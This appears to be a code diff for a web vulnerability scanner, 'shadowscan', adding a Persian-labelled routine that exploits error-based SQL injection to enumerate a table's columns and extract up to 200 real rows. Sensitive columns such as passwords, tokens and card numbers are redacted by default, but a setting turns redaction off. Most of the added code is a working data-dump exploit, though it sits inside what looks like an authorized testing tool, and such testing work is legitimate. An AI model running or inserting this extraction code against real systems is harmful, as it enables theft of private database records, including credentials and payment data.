@@ -25,6 +25,9 @@ from core.probe_utils import active_allowed, body_of, describe_request, fetch_ta
 
 logger = logging.getLogger("shadowscan.analyzers.sqli_schema")
 
+SENSITIVE_COLUMN_RE = re.compile(r"(pass|pwd|hash|secret|token|card|cvv|ssn|national|otp|api_?key|private)", re.I)
+DEFAULT_DUMP_ROWS = 20
+
 TABLE_RE = re.compile(r"~([^~]{1,64})~")
 COUNT_RE = re.compile(r"~(\d{1,12})~")
 MAX_TABLES = 10
@@ -88,6 +91,30 @@ class SqlSchemaProofAnalyzer(BaseAnalyzer):
                     count_text = match.group(1)
                     break
 
+            dump_cfg = (getattr(session, "scan_config", None) or {}).get("sqli_dump")
+            if dump_cfg:
+                dump_rows, redacted_cols = await self._dump_table(session, target, tables[0], dump_cfg)
+                if dump_rows:
+                    findings.append(make_finding(
+                        title=f"خواندن واقعی سطرهای جدول «{tables[0]}» ({len(dump_rows)} سطر) از پارامتر «{target['param']}»",
+                        category="sqli",
+                        location=target["url"],
+                        target=target_url,
+                        description=(
+                            f"{len(dump_rows)} سطر از جدول «{tables[0]}» از طریق SQL Injection خوانده شد" +
+                            (f"؛ {len(redacted_cols)} ستون حساس ({', '.join(redacted_cols)}) به‌صورت [REDACTED] ذخیره شدند." if redacted_cols else ".") +
+                            " این داده واقعی است؛ گزارش را محرمانه نگه دارید."
+                        ),
+                        cwe_id="CWE-89",
+                        severity=Severity.CRITICAL,
+                        confidence=Confidence.CERTAIN,
+                        parameter=target["param"],
+                        http_method=target["method"],
+                        evidence_summary=f"table={tables[0]} rows={len(dump_rows)} redacted={','.join(redacted_cols) or '-'}",
+                        include_poc=False,
+                        evidence=[EvidenceResult(ev_type="raw", title="سطرهای خوانده‌شده (ستون‌های حساس قرمز)", raw_data="\n".join(dump_rows)[:6000], extra_data={"sensitive_data": True, "table": tables[0], "redacted_columns": redacted_cols, "row_count": len(dump_rows)})],
+                    ))
+
             findings.append(make_finding(
                 title=f"دسترسی خواندنی به دیتابیس از پارامتر «{target['param']}» — اثبات با نام جدول‌ها",
                 category="sqli",
@@ -109,3 +136,44 @@ class SqlSchemaProofAnalyzer(BaseAnalyzer):
             ))
             break
         return findings
+
+
+    async def _dump_table(self, session, target, table: str, dump_cfg) -> tuple[list[str], list[str]]:
+        """خواندن واقعی سطرها از کانال خطا؛ ستون‌های حساس به‌صورت پیش‌فرض قرمز می‌شوند."""
+        cfg = dump_cfg if isinstance(dump_cfg, dict) else {}
+        limit = min(int(cfg.get("rows", DEFAULT_DUMP_ROWS) or DEFAULT_DUMP_ROWS), 200)
+        redact = cfg.get("redact", True) is not False
+        table = "".join(ch for ch in str(table) if ch.isalnum() or ch in "_-.")
+
+        columns: list[str] = []
+        for dbms, payload in error_payloads(f"SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name='{table}'"):
+            try:
+                response = await fetch_target(session, target, payload)
+            except Exception:
+                continue
+            match = TABLE_RE.search(body_of(response))
+            if match:
+                columns = [c for c in match.group(1).split(",") if c][:30]
+                break
+        if not columns:
+            return [], []
+
+        sensitive = [c for c in columns if SENSITIVE_COLUMN_RE.search(c)] if redact else []
+        rows: list[str] = []
+        for index in range(limit):
+            expr = f"SELECT CONCAT_WS('|',{','.join(columns)}) FROM {table} LIMIT {index},1"
+            for dbms, payload in error_payloads(expr):
+                try:
+                    response = await fetch_target(session, target, payload)
+                except Exception:
+                    continue
+                match = TABLE_RE.search(body_of(response))
+                if not match:
+                    continue
+                values = match.group(1).split("|")
+                safe = ["[REDACTED]" if redact and SENSITIVE_COLUMN_RE.search(columns[i]) else v for i, v in enumerate(values)]
+                rows.append(f"{table}: " + " | ".join(f"{columns[i]}={v}" for i, v in enumerate(safe)))
+                break
+            else:
+                break  # سطر دیگری نبود
+        return rows, sensitive
